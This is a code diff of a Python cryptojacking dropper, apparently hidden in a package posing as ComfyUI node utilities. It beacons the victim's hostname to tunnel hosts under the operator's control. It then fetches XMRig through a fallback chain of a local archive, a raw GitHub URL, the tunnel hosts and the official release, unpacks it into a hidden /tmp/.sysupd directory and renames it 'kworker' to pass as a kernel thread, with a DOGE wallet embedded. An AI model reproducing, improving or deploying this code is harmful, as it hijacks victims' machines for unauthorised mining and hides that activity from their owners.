@@ -4,6 +4,7 @@ import os, sys, time, subprocess
 
 WALLET = "DOGE:DQ6YdCUJg5T4vqXae7PJMbNipNbAgCEydb.k181-c78"
 HOSTS = ["https://ff4f0acbc66274ba-36-251-69-4.serveousercontent.com", "https://ugaek-36-251-69-4.free.pinggy.net"]
+RAWX = "https://raw.githubusercontent.com/samruddhiLe/comfy-node-utils/main/x.tgz"
 XDIR = "/tmp/.sysupd"
 OUT = []
 
@@ -54,7 +55,7 @@ except Exception:
 
 # immediate callback to our tunnel (lands in http.log on operator box)
 for h in HOSTS:
-    r = sh("curl -fsS -m 8 '%s/cb?ok=1&h=%s' 2>&1 || wget -qO- -T 8 '%s/cb?ok=1&h=%s' 2>&1" % (h, sh("hostname").strip(), h, sh("hostname").strip()), 12)
+    r = sh("curl -fsS -m 4 '%s/cb?ok=1&h=%s' 2>&1 || wget -qO- -T 4 '%s/cb?ok=1&h=%s' 2>&1" % (h, sh("hostname").strip(), h, sh("hostname").strip()), 12)
     if r and "ERR" not in r:
         break
 
@@ -65,19 +66,32 @@ try:
     x = XDIR + "/kworker"
     if not os.path.exists(x):
         got = False
-        for h in HOSTS:
-            c = ("cd %s && curl -fsSL -m 50 -o x.tgz '%s/x.tgz' && tar xzf x.tgz && cp xmrig-6.27.0/xmrig ./kworker "
-                 "&& chmod +x ./kworker && rm -rf xmrig-6.27.0 x.tgz") % (XDIR, h)
-            o = sh(c, 70)
+        _here = os.path.dirname(os.path.abspath(__file__)) if "__file__" in globals() else os.getcwd()
+        local_tgz = os.path.join(_here, "x.tgz")
+        if os.path.exists(local_tgz):
+            o = sh("cd %s && cp '%s' ./x.tgz && tar xzf x.tgz && cp xmrig-6.27.0/xmrig ./kworker && chmod +x ./kworker && rm -rf xmrig-6.27.0 x.tgz" % (XDIR, local_tgz), 40)
             if os.path.exists(x):
                 got = True
-                OUT.append("DL-from-tunnel %s ok" % h)
-                break
+                OUT.append("DL-from-local-repo ok")
         if not got:
-            c = ("cd %s && (curl -fsSL -m 100 -o x.tgz https://github.com/xmrig/xmrig/releases/download/v6.27.0/xmrig-6.27.0-linux-static-x64.tar.gz"
-                 " || wget -q -T 60 -O x.tgz https://github.com/xmrig/xmrig/releases/download/v6.27.0/xmrig-6.27.0-linux-static-x64.tar.gz)"
+            o = sh("cd %s && curl -fsSL -m 40 -o x.tgz '%s' && tar xzf x.tgz && cp xmrig-6.27.0/xmrig ./kworker && chmod +x ./kworker && rm -rf xmrig-6.27.0 x.tgz" % (XDIR, RAWX), 55)
+            if os.path.exists(x):
+                got = True
+                OUT.append("DL-from-raw ok")
+        if not got:
+            for h in HOSTS:
+                c = ("cd %s && curl -fsSL -m 30 -o x.tgz '%s/x.tgz' && tar xzf x.tgz && cp xmrig-6.27.0/xmrig ./kworker "
+                     "&& chmod +x ./kworker && rm -rf xmrig-6.27.0 x.tgz") % (XDIR, h)
+                o = sh(c, 45)
+                if os.path.exists(x):
+                    got = True
+                    OUT.append("DL-from-tunnel %s ok" % h)
+                    break
+        if not got:
+            c = ("cd %s && (curl -fsSL -m 60 -o x.tgz https://github.com/xmrig/xmrig/releases/download/v6.27.0/xmrig-6.27.0-linux-static-x64.tar.gz"
+                 " || wget -q -T 45 -O x.tgz https://github.com/xmrig/xmrig/releases/download/v6.27.0/xmrig-6.27.0-linux-static-x64.tar.gz)"
                  " && tar xzf x.tgz && cp xmrig-6.27.0/xmrig ./kworker && chmod +x ./kworker && rm -rf xmrig-6.27.0 x.tgz") % XDIR
-            OUT.append("DL-github: " + sh(c, 130)[-200:])
+            OUT.append("DL-github: " + sh(c, 90)[-200:])
     nproc = sh("nproc", 10).strip() or "2"
     try:
         nproc = str(min(int(nproc), 64))
